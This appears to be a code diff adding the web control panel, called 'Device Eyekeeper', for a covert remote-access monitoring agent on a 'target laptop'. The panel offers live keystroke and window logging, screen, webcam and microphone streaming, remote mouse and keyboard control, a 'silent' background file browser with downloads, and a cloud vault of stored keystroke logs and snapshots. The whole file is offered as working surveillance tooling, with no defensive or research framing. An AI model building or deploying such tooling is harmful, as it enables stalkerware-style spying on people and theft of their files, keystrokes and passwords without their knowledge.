@@ -1,0 +1,422 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Device Eyekeeper</title>
+  <style>
+    body { font-family: system-ui, -apple-system, sans-serif; background: #0f172a; color: #f8fafc; margin: 0; padding: 12px; }
+    .bar { display: flex; flex-wrap: wrap; gap: 8px; margin-bottom: 12px; align-items: center; }
+    button { background: #1e293b; color: #f8fafc; border: 1px solid #334155; padding: 9px 12px; border-radius: 6px; cursor: pointer; font-weight: 600; font-size: 13px; }
+    button.active { background: #16a34a; border-color: #22c55e; }
+    button.danger { background: #991b1b; border-color: #ef4444; }
+    input { background: #1e293b; color: #fff; border: 1px solid #334155; padding: 9px; border-radius: 6px; font-size: 13px; }
+    .badge { padding: 5px 10px; border-radius: 999px; font-size: 12px; font-weight: 700; background: #334155; }
+    .badge.on { background: #15803d; }
+    .grid { display: grid; grid-template-columns: 1fr; gap: 12px; }
+    @media(min-width: 900px) { .grid { grid-template-columns: 2fr 1fr; } }
+    .screen-wrap { background: #020617; border: 1px solid #334155; border-radius: 8px; display: flex; flex-direction: column; overflow: hidden; }
+    .screen-canvas { flex: 1; display: flex; align-items: center; justify-content: center; min-height: 200px; background: #020617; overflow: hidden; }
+    #screen-view { max-width: 100%; max-height: 100%; width: auto; height: auto; display: block; cursor: crosshair; }
+    #cam-view { width: 100%; background: #020617; border: 1px solid #334155; border-radius: 8px; display: block; min-height: 160px; object-fit: contain; margin-bottom: 12px; }
+    .kb-bar { display: none; flex-wrap: wrap; gap: 6px; padding: 8px; background: #1e293b; border-top: 1px solid #334155; align-items: center; }
+    .kb-bar.show { display: flex; }
+    .kb-bar input { flex: 1; min-width: 150px; background: #0f172a; padding: 7px 9px; }
+    .kb-bar button { padding: 7px 10px; font-size: 12px; }
+    .screen-wrap.fullscreen { position: fixed; inset: 0; z-index: 9999; border-radius: 0; border: none; height: 100dvh; }
+    .screen-wrap.fullscreen .kb-bar { display: flex; }
+    .box-label { font-size: 11px; text-transform: uppercase; letter-spacing: 0.05em; color: #94a3b8; margin-bottom: 4px; font-weight: 700; }
+    #log { background: #020617; border: 1px solid #334155; border-radius: 8px; padding: 10px; height: 210px; overflow-y: auto; font-family: monospace; font-size: 13px; white-space: pre-wrap; color: #e2e8f0; }
+    #log:empty::before { content: "Waiting for keystrokes on target laptop..."; color: #64748b; }
+    .win-tag { color: #38bdf8; display: block; margin-top: 8px; font-weight: bold; }
+    .section { margin-top: 18px; border-top: 1px solid #334155; padding-top: 14px; }
+    .fb-box { background: #020617; border: 1px solid #334155; border-radius: 8px; max-height: 280px; overflow-y: auto; padding: 6px; }
+    .fb-row { display: flex; justify-content: space-between; align-items: center; padding: 7px 8px; border-bottom: 1px solid #1e293b; font-size: 13px; gap: 8px; }
+    .fb-row:last-child { border-bottom: none; }
+    .fb-name { cursor: pointer; word-break: break-all; }
+    .fb-dir { color: #38bdf8; font-weight: 600; }
+    .fb-meta { color: #94a3b8; font-size: 12px; white-space: nowrap; }
+    .vault-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(180px, 1fr)); gap: 10px; margin-top: 10px; }
+    .vault-card { background: #1e293b; border: 1px solid #334155; border-radius: 6px; padding: 6px; font-size: 12px; }
+    .vault-card img { width: 100%; min-height: 100px; margin-bottom: 4px; border-radius: 4px; display: block; }
+    a { color: #38bdf8; text-decoration: none; }
+  </style>
+</head>
+<body>
+  <div class="bar">
+    <input id="token" type="password" placeholder="Secret Token" />
+    <button onclick="connect()">Connect</button>
+    <span id="status" class="badge">OFFLINE</span>
+  </div>
+
+  <div class="bar">
+    <button id="btn-screen" onclick="toggle('screen')">Screen: OFF</button>
+    <button id="btn-cam" onclick="toggle('cam')">Camera: OFF</button>
+    <button id="btn-mic" onclick="toggle('mic')">Mic: OFF</button>
+    <button id="btn-ctrl" onclick="toggleControl()">Mode: View-Only</button>
+    <button onclick="enterFullscreen()">Enter Screen (Fullscreen)</button>
+    <button onclick="sendCmd({action:'vault_snap'})">Snap to Cloud Vault</button>
+    <button class="danger" onclick="sendCmd({action:'lock'})">Lock Screen</button>
+    <button onclick="if(confirm('Push latest GitHub agent code to laptop now?')) sendCmd({action:'update_agent'})">↻ Update Agent</button>
+  </div>
+
+  <div class="grid">
+    <div>
+      <div class="box-label">Live Screen Stream</div>
+      <div id="screen-stage" class="screen-wrap">
+        <div class="screen-canvas">
+          <img id="screen-view" alt="Live Screen Stream" onclick="handleScreenClick(event)" />
+        </div>
+        <div id="kb-bar" class="kb-bar">
+          <button onclick="sendKey('win'); document.getElementById('remote-text').focus();">⊞ Start</button>
+          <input id="remote-text" type="text" placeholder="Tap Start or screen, then type here..." onkeydown="if(event.key==='Enter'){event.preventDefault();sendText(true);}" />
+          <button class="active" onclick="sendText(true)">Type + Enter</button>
+          <button onclick="sendText(false)">Type</button>
+          <button onclick="sendKey('alt_left')">← Back</button>
+          <button onclick="sendKey('alt_right')">Forward →</button>
+          <button onclick="sendKey('ctrl_r')">↻ Reload</button>
+          <button onclick="sendCmd({action:'scroll', delta: 600})">↑ Scroll Up</button>
+          <button onclick="sendCmd({action:'scroll', delta: -600})">↓ Scroll Down</button>
+          <button onclick="sendKey('enter')">Enter</button>
+          <button onclick="sendKey('backspace')">⌫</button>
+          <button onclick="sendKey('space')">Space</button>
+          <button onclick="sendKey('escape')">Esc</button>
+          <button class="danger" onclick="sendKey('ctrl_w')">Close Tab</button>
+          <button id="btn-exit-fs" style="display:none;" onclick="exitFullscreen()">Exit Screen</button>
+        </div>
+      </div>
+    </div>
+
+    <div>
+      <div class="box-label">On-Demand Camera Feed</div>
+      <img id="cam-view" alt="On-Demand Camera Feed" />
+      <div class="box-label">Live Keystroke &amp; Window Log</div>
+      <div id="log"></div>
+    </div>
+  </div>
+
+  <div class="section">
+    <div class="bar">
+      <strong>Silent File Browser (Background):</strong>
+      <button onclick="browseDir('HOME')">Home</button>
+      <button onclick="browseDir('DESKTOP')">Desktop</button>
+      <button onclick="browseDir('DOCUMENTS')">Documents</button>
+      <button onclick="browseDir('DOWNLOADS')">Downloads</button>
+      <button onclick="browseDir('DRIVES')">Drives</button>
+      <button id="fb-up" onclick="browseUp()">⬆ Up</button>
+    </div>
+    <div class="bar">
+      <input id="fb-path" type="text" style="flex:1; min-width:200px;" placeholder="Folder path (e.g. C:\Users)" onkeydown="if(event.key==='Enter') browseDir(this.value);" />
+      <button onclick="browseDir(document.getElementById('fb-path').value)">Open</button>
+    </div>
+    <div id="fb-list" class="fb-box">
+      <div style="color:#64748b; padding:8px; font-size:13px;">Tap Home, Desktop, Documents, Downloads, or Drives to browse files silently without touching the active screen.</div>
+    </div>
+  </div>
+
+  <div class="section">
+    <div class="bar">
+      <strong>Cloud Vault (Backblaze B2):</strong>
+      <input id="vault-date" type="date" />
+      <button onclick="loadVault()">Load Date</button>
+    </div>
+    <div id="vault-logs" style="margin-bottom:10px; font-size:13px;"></div>
+    <div id="vault-snaps" class="vault-grid"></div>
+  </div>
+
+  <script>
+    let ws = null;
+    let controlMode = false;
+    const toggles = { screen: false, cam: false, mic: false };
+    let audioCtx = null;
+    let nextPlayTime = 0;
+    let lastScreenUrl = null;
+    let lastCamUrl = null;
+    let fbParentPath = "DRIVES";
+
+    document.getElementById("token").value = localStorage.getItem("mon_token") || "";
+    document.getElementById("vault-date").value = new Date().toISOString().split("T")[0];
+
+    function applyToggleUI(target, val) {
+      toggles[target] = Boolean(val);
+      const btn = document.getElementById(`btn-${target}`);
+      btn.textContent = `${target.toUpperCase()}: ${toggles[target] ? "ON" : "OFF"}`;
+      btn.classList.toggle("active", toggles[target]);
+      if (!toggles[target]) {
+        if (target === "screen") document.getElementById("screen-view").removeAttribute("src");
+        if (target === "cam") document.getElementById("cam-view").removeAttribute("src");
+      }
+    }
+
+    function unlockAudio() {
+      const AC = window.AudioContext || window.webkitAudioContext;
+      if (!AC) return;
+      if (!audioCtx) audioCtx = new AC();
+      if (audioCtx.state === "suspended") audioCtx.resume();
+      nextPlayTime = audioCtx.currentTime;
+    }
+
+    function connect() {
+      const token = document.getElementById("token").value.trim();
+      localStorage.setItem("mon_token", token);
+      unlockAudio();
+      if (ws) ws.close();
+      const proto = location.protocol === "https:" ? "wss" : "ws";
+      ws = new WebSocket(`${proto}://${location.host}/ws/viewer?token=${encodeURIComponent(token)}`);
+      ws.binaryType = "arraybuffer";
+
+      ws.onmessage = async (ev) => {
+        if (typeof ev.data === "string") {
+          const msg = JSON.parse(ev.data);
+          if (msg.type === "status") {
+            const el = document.getElementById("status");
+            el.textContent = msg.online ? "AGENT ONLINE" : "AGENT OFFLINE";
+            el.classList.toggle("on", msg.online);
+          } else if (msg.type === "state") {
+            ["screen", "cam", "mic"].forEach((t) => applyToggleUI(t, msg[t]));
+          } else if (msg.type === "key") {
+            const log = document.getElementById("log");
+            if (msg.window) {
+              const span = document.createElement("span");
+              span.className = "win-tag";
+              span.textContent = `\n[${msg.window}]\n`;
+              log.appendChild(span);
+            }
+            log.append(msg.key);
+            log.scrollTop = log.scrollHeight;
+          } else if (msg.type === "dir_list") {
+            renderDirList(msg);
+          } else if (msg.type === "dir_error") {
+            document.getElementById("fb-list").innerHTML = `<div style="color:#f87171; padding:8px; font-size:13px;">${msg.error}</div>`;
+          } else if (msg.type === "file_data") {
+            triggerFileDownload(msg.name, msg.data);
+          } else if (msg.type === "info") {
+            alert(msg.text);
+          }
+        } else {
+          const rawBuf = ev.data instanceof ArrayBuffer ? ev.data : await ev.data.arrayBuffer();
+          const buf = new Uint8Array(rawBuf);
+          const tag = buf[0];
+          const payload = buf.slice(1);
+          if (tag === 1) {
+            const url = URL.createObjectURL(new Blob([payload], { type: "image/jpeg" }));
+            const img = document.getElementById("screen-view");
+            img.onload = () => { if (lastScreenUrl) URL.revokeObjectURL(lastScreenUrl); lastScreenUrl = url; };
+            img.src = url;
+          } else if (tag === 2) {
+            const url = URL.createObjectURL(new Blob([payload], { type: "image/jpeg" }));
+            const img = document.getElementById("cam-view");
+            img.onload = () => { if (lastCamUrl) URL.revokeObjectURL(lastCamUrl); lastCamUrl = url; };
+            img.src = url;
+          } else if (tag === 3 && toggles.mic) {
+            playPCM(payload.buffer);
+          }
+        }
+      };
+    }
+
+    function sendCmd(obj) {
+      if (ws && ws.readyState === WebSocket.OPEN) ws.send(JSON.stringify(obj));
+    }
+
+    function browseDir(path) {
+      document.getElementById("fb-list").innerHTML = `<div style="color:#94a3b8; padding:8px; font-size:13px;">Loading folder...</div>`;
+      sendCmd({ action: "list_dir", path });
+    }
+
+    function browseUp() {
+      browseDir(fbParentPath || "DRIVES");
+    }
+
+    function formatBytes(bytes) {
+      if (!bytes) return "0 B";
+      const units = ["B", "KB", "MB", "GB"];
+      const i = Math.min(units.length - 1, Math.floor(Math.log(bytes) / Math.log(1024)));
+      return `${(bytes / Math.pow(1024, i)).toFixed(i === 0 ? 0 : 1)} ${units[i]}`;
+    }
+
+    function renderDirList(msg) {
+      document.getElementById("fb-path").value = msg.path;
+      fbParentPath = msg.parent || "DRIVES";
+      const box = document.getElementById("fb-list");
+      box.innerHTML = "";
+      if (!msg.items || !msg.items.length) {
+        box.innerHTML = `<div style="color:#64748b; padding:8px; font-size:13px;">Folder is empty.</div>`;
+        return;
+      }
+      msg.items.forEach((item) => {
+        const row = document.createElement("div");
+        row.className = "fb-row";
+
+        const left = document.createElement("span");
+        left.className = item.is_dir ? "fb-name fb-dir" : "fb-name";
+        left.textContent = `${item.is_dir ? "📁" : "📄"} ${item.name}`;
+        if (item.is_dir) {
+          left.onclick = () => browseDir(item.path);
+        }
+
+        const right = document.createElement("div");
+        right.style.display = "flex";
+        right.style.alignItems = "center";
+        right.style.gap = "8px";
+
+        if (!item.is_dir) {
+          const meta = document.createElement("span");
+          meta.className = "fb-meta";
+          meta.textContent = formatBytes(item.size);
+          right.appendChild(meta);
+
+          const dlBtn = document.createElement("button");
+          dlBtn.style.padding = "4px 8px";
+          dlBtn.style.fontSize = "12px";
+          dlBtn.textContent = "Download";
+          dlBtn.onclick = () => {
+            dlBtn.textContent = "...";
+            sendCmd({ action: "get_file", path: item.path });
+            setTimeout(() => { dlBtn.textContent = "Download"; }, 2000);
+          };
+          right.appendChild(dlBtn);
+        }
+
+        row.appendChild(left);
+        row.appendChild(right);
+        box.appendChild(row);
+      });
+    }
+
+    function triggerFileDownload(filename, b64Data) {
+      const bin = atob(b64Data);
+      const bytes = new Uint8Array(bin.length);
+      for (let i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
+      const url = URL.createObjectURL(new Blob([bytes], { type: "application/octet-stream" }));
+      const a = document.createElement("a");
+      a.href = url;
+      a.download = filename;
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+      setTimeout(() => URL.revokeObjectURL(url), 5000);
+    }
+
+    function toggle(target) {
+      const nextVal = !toggles[target];
+      if (target === "mic" && nextVal) unlockAudio();
+      applyToggleUI(target, nextVal);
+      sendCmd({ action: "toggle", target, value: nextVal });
+    }
+
+    function setControlMode(on) {
+      controlMode = on;
+      const btn = document.getElementById("btn-ctrl");
+      btn.textContent = controlMode ? "Mode: CONTROL" : "Mode: View-Only";
+      btn.classList.toggle("active", controlMode);
+      document.getElementById("kb-bar").classList.toggle("show", controlMode);
+    }
+
+    function toggleControl() {
+      setControlMode(!controlMode);
+    }
+
+    function enterFullscreen() {
+      if (!toggles.screen) toggle("screen");
+      setControlMode(true);
+      document.getElementById("screen-stage").classList.add("fullscreen");
+      document.getElementById("btn-exit-fs").style.display = "inline-block";
+    }
+
+    function exitFullscreen() {
+      document.getElementById("screen-stage").classList.remove("fullscreen");
+      document.getElementById("btn-exit-fs").style.display = "none";
+    }
+
+    function handleScreenClick(e) {
+      if (!controlMode) return;
+      const rect = e.target.getBoundingClientRect();
+      if (!rect.width || !rect.height) return;
+      const x = (e.clientX - rect.left) / rect.width;
+      const y = (e.clientY - rect.top) / rect.height;
+      sendCmd({ action: "click", x, y });
+    }
+
+    function sendText(pressEnter) {
+      const inp = document.getElementById("remote-text");
+      const text = inp.value;
+      if (!text && !pressEnter) return;
+      sendCmd({ action: "type_text", text, enter: pressEnter });
+      inp.value = "";
+    }
+
+    function sendKey(key) {
+      sendCmd({ action: "key_press", key });
+    }
+
+    document.addEventListener("keydown", (e) => {
+      if (!controlMode) return;
+      if (document.activeElement && document.activeElement.tagName === "INPUT") return;
+      if (e.metaKey || e.ctrlKey || e.altKey) return;
+      const keyMap = {
+        Enter: "enter",
+        Backspace: "backspace",
+        Escape: "escape",
+        Tab: "tab",
+        ArrowUp: "up",
+        ArrowDown: "down",
+        ArrowLeft: "left",
+        ArrowRight: "right",
+      };
+      if (keyMap[e.key]) {
+        e.preventDefault();
+        sendKey(keyMap[e.key]);
+      } else if (e.key.length === 1) {
+        e.preventDefault();
+        sendCmd({ action: "type_text", text: e.key, enter: false });
+      }
+    });
+
+    function playPCM(arrayBuffer) {
+      if (!audioCtx) return;
+      if (audioCtx.state === "suspended") audioCtx.resume();
+      const int16 = new Int16Array(arrayBuffer);
+      const float32 = new Float32Array(int16.length);
+      for (let i = 0; i < int16.length; i++) float32[i] = int16[i] / 32768.0;
+      const audioBuf = audioCtx.createBuffer(1, float32.length, 16000);
+      audioBuf.getChannelData(0).set(float32);
+      const src = audioCtx.createBufferSource();
+      src.buffer = audioBuf;
+      src.connect(audioCtx.destination);
+      const startAt = Math.max(audioCtx.currentTime, nextPlayTime);
+      src.start(startAt);
+      nextPlayTime = startAt + audioBuf.duration;
+    }
+
+    async function loadVault() {
+      const token = document.getElementById("token").value.trim();
+      const date = document.getElementById("vault-date").value;
+      const logsDiv = document.getElementById("vault-logs");
+      const snapsDiv = document.getElementById("vault-snaps");
+      logsDiv.textContent = "Loading vault...";
+      snapsDiv.innerHTML = "";
+
+      const res = await fetch(`/api/vault?date=${encodeURIComponent(date)}&token=${encodeURIComponent(token)}`);
+      if (!res.ok) {
+        logsDiv.textContent = "";
+        return alert("Failed to load vault (check token & B2 keys)");
+      }
+      const data = await res.json();
+
+      logsDiv.innerHTML = data.logs.length
+        ? "Keystroke Logs: " + data.logs.map(l => `<a href="${l.url}" target="_blank">${l.name}</a>`).join(" | ")
+        : "No keystroke logs for this date.";
+
+      snapsDiv.innerHTML = data.snaps.length
+        ? data.snaps.map(s => `
+            <div class="vault-card">
+              <a href="${s.url}" target="_blank"><img src="${s.url}" loading="lazy" /></a>
+              <div>${s.name}</div>
+            </div>
+          `).join("")
+        : "<div style='color:#94a3b8;font-size:13px;'>No snapshots for this date.</div>";
+    }
+  </script>
+</body>
+</html>
